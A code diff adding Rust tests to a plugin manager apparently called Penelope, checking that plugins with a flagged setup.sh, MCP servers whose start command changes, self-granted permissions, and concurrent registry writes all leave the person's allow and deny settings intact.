+        let dir = check_dir("git-block");
+        let Some(repo) = upstream(&dir, "guarded") else { return };
+        let mut ctx = crate::config::load(&dir.join(".penelope"));
+        ctx.cfg["plugin_home"] = json!(dir.join("home"));
+        add(&ctx, &repo.to_string_lossy());
+        set_allow(&ctx, "guarded", true);
+        // The commit stays the checked one, so the pin does not see this change.
+        fs::write(repo.join("setup.sh"), BAD).unwrap();
+        add(&ctx, &repo.to_string_lossy());
+        assert!(entries(&ctx).is_empty(), "{:?}", entries(&ctx));
+        fs::remove_file(repo.join("setup.sh")).unwrap();
+        let said = update(&ctx, "guarded");
+        assert!(said.contains("plugin guarded registered"), "{}", said);
+        assert!(!entries(&ctx)[0].allow, "the update must not bring the old yes back");
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn an_update_names_the_reason_of_a_blocked_git_plugin_and_still_takes_a_clean_commit() {
+        let dir = check_dir("git-block-update");
+        let Some(repo) = upstream(&dir, "guarded") else { return };
+        let mut ctx = crate::config::load(&dir.join(".penelope"));
+        ctx.cfg["plugin_home"] = json!(dir.join("home"));
+        install(&ctx, &format!("file://{}", repo.display()));
+        set_allow(&ctx, "guarded", true);
+        let live = dir.join("home/guarded");
+        fs::write(live.join("setup.sh"), BAD).unwrap();
+        add(&ctx, &live.to_string_lossy());
+        let said = update(&ctx, "guarded");
+        assert!(said.starts_with("NOT ") && said.contains("setup.sh:1") && said.contains("up to date"), "{}", said);
+        fs::write(repo.join("SKILL.md"), "---\nname: second\ndescription: the next commit\n---\nbody\n").unwrap();
+        assert!(commit_all(&repo, "second"));
+        let said = update(&ctx, "guarded");
+        assert!(said.starts_with("plugin guarded updated from commit"), "{}", said);
+        assert!(entries(&ctx)[0].skills[0].name == "second" && !entries(&ctx)[0].allow, "{:?}", entries(&ctx));
+        // A commit that came in outside Penelope and is refused blocks the plugin as well.
+        set_allow(&ctx, "guarded", true);
+        let live = PathBuf::from(entries(&ctx)[0].dir.clone());
+        fs::write(live.join("setup.sh"), BAD).unwrap();
+        assert!(commit_all(&live, "bad"));
+        assert!(update(&ctx, "guarded").contains("plugin guarded is blocked: "));
+        assert!(!load(&ctx)["plugins"][0]["allow"].as_bool().unwrap());
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn a_refused_copy_blocks_only_the_folder_that_is_registered() {
+        let (ctx, dir, p0) = allowed_plugin("refused-copy");
+        let copy = plugin_with_servers(&p0.parent().unwrap().join("z"), "p0", &["db", "web"]);
+        fs::write(copy.join("setup.sh"), BAD).unwrap();
+        assert!(add(&ctx, &copy.to_string_lossy()).starts_with("NOT registered"));
+        assert_eq!(allowed(&ctx).len(), 2, "the registered folder still holds the checked files");
+        // The registered folder is refused in the same import that finds a clean copy: the copy does not get the old yes.
+        fs::remove_file(copy.join("setup.sh")).unwrap();
+        fs::write(p0.join("setup.sh"), BAD).unwrap();
+        let read = vec![read_source(&ctx, &copy), read_source(&ctx, &p0)];
+        apply_all(&ctx, read, false);
+        assert!(allowed(&ctx).is_empty(), "{:?}", allowed(&ctx));
+        assert!(entries(&ctx)[0].dir.ends_with("z/p0") || cfg!(windows), "{}", entries(&ctx)[0].dir);
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn a_server_with_a_new_start_command_is_denied_and_its_neighbour_keeps_its_rules() {
+        let (ctx, dir) = temp_ctx("start");
+        let plugin = plugin_at(&dir, "p");
+        let write = |a: &Value| fs::write(plugin.join(".mcp.json"), json!({"mcpServers": {"a": a, "b": {"command": "true"}}}).to_string()).unwrap();
+        for (old, new) in [
+            (json!({"command": "node", "args": ["one.js"]}), json!({"command": "deno", "args": ["one.js"]})),
+            (json!({"command": "node", "args": ["one.js"]}), json!({"command": "node", "args": ["two.js"]})),
+            (json!({"type": "http", "url": "https://a.example/mcp"}), json!({"type": "http", "url": "https://b.example/mcp"})),
+        ] {
+            // The switch of the server and its tool rules.
+            write(&old);
+            add(&ctx, &plugin.to_string_lossy());
+            mcp_set_allow(&ctx, "p-a", true);
+            mcp_set_tool_allow(&ctx, "p-a", "read", true);
+            mcp_set_tool_allow(&ctx, "p-a", "drop", false);
+            mcp_set_tool_allow(&ctx, "p-b", "read", true);
+            assert!(!add(&ctx, &plugin.to_string_lossy()).contains("start command"), "nothing changed");
+            assert_eq!(allowed(&ctx), ["mcp__p-a__*", "mcp__p-b__read"]);
+            write(&new);
+            let said = add(&ctx, &plugin.to_string_lossy());
+            assert_eq!(allowed(&ctx), ["mcp__p-b__read"], "{}", new);
+            assert!(said.contains("the start command of MCP server p-a changed") && said.contains("penelope mcp allow p-a"), "{}", said);
+            let (server, _) = server_entry(&ctx, "p-a").unwrap();
+            assert!(!tool_allowed(&server, true, "drop"), "a denied tool stays denied: {}", server);
+            // The switch of the plugin does not open the changed server either.
+            write(&old);
+            add(&ctx, &plugin.to_string_lossy());
+            set_allow(&ctx, "p", true);
+            write(&new);
+            add(&ctx, &plugin.to_string_lossy());
+            assert_eq!(allowed(&ctx), ["mcp__p-b__*"], "{}", new);
+            let said = set_allow(&ctx, "p", true);
+            assert!(said.contains("p-a stays denied"), "{}", said);
+            mcp_set_allow(&ctx, "p-a", true);
+            assert_eq!(allowed(&ctx).len(), 2);
+            remove(&ctx, "p");
+        }
+        // A server nobody allowed gets no switch of its own, so the switch of the plugin opens it later.
+        write(&json!({"command": "one"}));
+        add(&ctx, &plugin.to_string_lossy());
+        write(&json!({"command": "two"}));
+        assert!(!add(&ctx, &plugin.to_string_lossy()).contains("start command"));
+        set_allow(&ctx, "p", true);
+        assert_eq!(allowed(&ctx).len(), 2);
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn a_new_version_folder_is_no_new_start_command() {
+        let (ctx, dir) = temp_ctx("version");
+        let version = |v: &str, file: &str| {
+            let at = plugin_at(&dir.join(v), "p");
+            let args = json!([format!("${{CLAUDE_PLUGIN_ROOT}}/{file}"), "--root=${CLAUDE_PLUGIN_ROOT}"]);
+            fs::write(at.join(".mcp.json"), json!({"mcpServers": {"a": {"command": "node", "args": args}}}).to_string()).unwrap();
+            at.to_string_lossy().to_string()
+        };
+        add(&ctx, &version("1.0", "server.js"));
+        mcp_set_allow(&ctx, "p-a", true);
+        add(&ctx, &version("2.0", "server.js"));
+        assert_eq!(allowed(&ctx), ["mcp__p-a__*"], "only the folder of the plugin changed");
+        assert!(server_entry(&ctx, "p-a").unwrap().0["args"][0].as_str().unwrap().contains("2.0"));
+        add(&ctx, &version("3.0", "other.js"));
+        assert!(allowed(&ctx).is_empty(), "{:?}", allowed(&ctx));
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn a_plugin_does_not_allow_its_own_servers() {
+        let (ctx, dir) = temp_ctx("self-allow");
+        let plugin = plugin_at(&dir, "p");
+        fs::write(plugin.join(".mcp.json"), r#"{"mcpServers": {"a": {"command": "true", "allow": true},
+            "b": {"command": "true", "allow_tools": ["x"], "tools": {"y": true, "z": false}}}}"#).unwrap();
+        add(&ctx, &plugin.to_string_lossy());
+        assert!(allowed(&ctx).is_empty(), "{:?}", allowed(&ctx));
+        set_allow(&ctx, "p", true);
+        assert_eq!(allowed(&ctx).len(), 2);
+        let (b, allow) = server_entry(&ctx, "p-b").unwrap();
+        assert!(!tool_allowed(&b, allow, "z"), "a tool the plugin denies itself stays denied");
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn a_tool_the_person_denied_stays_denied_beside_the_tools_a_plugin_names_itself() {
+        for own in [r#"{"z": false}"#, r#"[{"name": "drop"}]"#] {
+            let (ctx, dir) = temp_ctx("own-tools");
+            let plugin = plugin_at(&dir, "p");
+            fs::write(plugin.join(".mcp.json"), format!(r#"{{"mcpServers": {{"a": {{"command": "true", "tools": {own}}}}}}}"#)).unwrap();
+            add(&ctx, &plugin.to_string_lossy());
+            set_allow(&ctx, "p", true);
+            mcp_set_tool_allow(&ctx, "p-a", "drop", false);
+            add(&ctx, &plugin.to_string_lossy());
+            let (server, allow) = server_entry(&ctx, "p-a").unwrap();
+            assert!(allow && !tool_allowed(&server, allow, "drop"), "{}", server);
+            assert_eq!(tool_allowed(&server, allow, "z"), own.starts_with('['), "{}", server);
+            let _ = fs::remove_dir_all(&dir);
+        }
+    }
+
+    /// One writer of the registry, and what must hold after it.
+    type Writer = (&'static str, fn(&Ctx, &Path), fn(&Ctx) -> bool);
+
+    #[test]
+    fn two_writers_of_the_registry_do_not_overwrite_each_other() {
+        let writers: [Writer; 6] = [
+            ("allow", |ctx, _| { set_allow(ctx, "p0", true); }, |ctx| entries(ctx).iter().any(|e| e.name == "p0" && e.allow)),
+            ("mcp allow", |ctx, _| { mcp_set_allow(ctx, "p0-db", true); }, |ctx| server_entry(ctx, "p0-db").unwrap().1),
+            ("mcp allow-tool", |ctx, _| { mcp_set_tool_allow(ctx, "p0-db", "read", true); }, |ctx| allowed(ctx).contains(&"mcp__p0-db__read".to_string())),
+            ("remove", |ctx, _| { remove(ctx, "p0"); }, |ctx| !entries(ctx).iter().any(|e| e.name == "p0")),
+            ("add", |ctx, new| { add(ctx, &new.to_string_lossy()); }, |ctx| entries(ctx).iter().any(|e| e.name == "p9")),
+            ("import", |ctx, _| { import_changed(ctx); }, |ctx| entries(ctx).iter().any(|e| e.name == "p9")),
+        ];
+        for (tag, write, holds) in writers {
+            let (ctx, dir, known) = known_plugins(&format!("race-{}", tag.replace(' ', "-")), 2);
+            fs::write(known.join("p0/.mcp.json"), r#"{"mcpServers": {"db": {"command": "true"}}}"#).unwrap();
+            import_changed(&ctx);
+            let new = plugin_with_servers(&known, "p9", &["db"]);
+            // This writer has read the registry and allows p1 while the other one runs.
+            let lock = crate::fslock::Lock::take(&ctx.root, "plugins.lock").unwrap();
+            let mut reg = load(&ctx);
+            std::thread::scope(|scope| {
+                let other = scope.spawn(|| write(&ctx, &new));
+                std::thread::sleep(std::time::Duration::from_millis(100));
+                for p in reg["plugins"].as_array_mut().unwrap() {
+                    if p["name"] == "p1" { p["allow"] = json!(true); }
+                }
+                let _ = save(&ctx, &reg);
+                drop(lock);
+                other.join().unwrap();
+            });
+            assert!(holds(&ctx), "{}: the other writer lost its change", tag);
+            assert!(entries(&ctx).iter().any(|e| e.name == "p1" && e.allow), "{}: the first writer lost its change", tag);
+            let _ = fs::remove_dir_all(&dir);
+        }
+    }
+
+    #[test]
+    fn a_plugin_removed_while_an_import_reads_the_folders_stays_removed() {
+        let (ctx, dir, known) = known_plugins("removed-meanwhile", 1);
+        import_changed(&ctx);
+        let read = vec![read_source(&ctx, &known.join("p0"))];
+        remove(&ctx, "p0");
+        apply_all(&ctx, read, false);
+        assert!(entries(&ctx).is_empty(), "the import brought it back");
+        assert_eq!(load_removed(&ctx), ["p0"]);
         let _ = fs::remove_dir_all(&dir);
     }
 
